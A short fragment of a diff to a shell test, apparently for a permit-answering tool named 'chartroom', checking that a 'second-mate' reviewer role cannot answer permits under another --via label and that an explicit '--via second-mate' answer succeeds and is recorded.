+    run env CHARTROOM_SECOND_MATE_RUN=1 CHARTROOM_SECOND_MATE_TASK="$id" "$CHARTROOM" permit answer "$id/$cid" once --by second-mate --via "$via_bad" --ruling "$r_text"
+    [ "$status" -ne 0 ]
+    [[ "$output" == *"may only use --via second-mate"* ]]
+    [ ! -f "$CHARTROOM_HOME/permits/$id/$cid.answer.json" ]
+  done
+
+  # Explicit --via second-mate succeeds and stamps via=second-mate.
+  cid="$(write_r17_card commander:unlisted "cat /var/tmp/smprobe/x")"
+  run answer "$id/$cid" once --by second-mate --via second-mate --ruling "$r_text"
+  [ "$status" -eq 0 ]
+  [ "$(jq -r '.via' "$CHARTROOM_HOME/permits/$id/$cid.answer.json")" = "second-mate" ]
 }
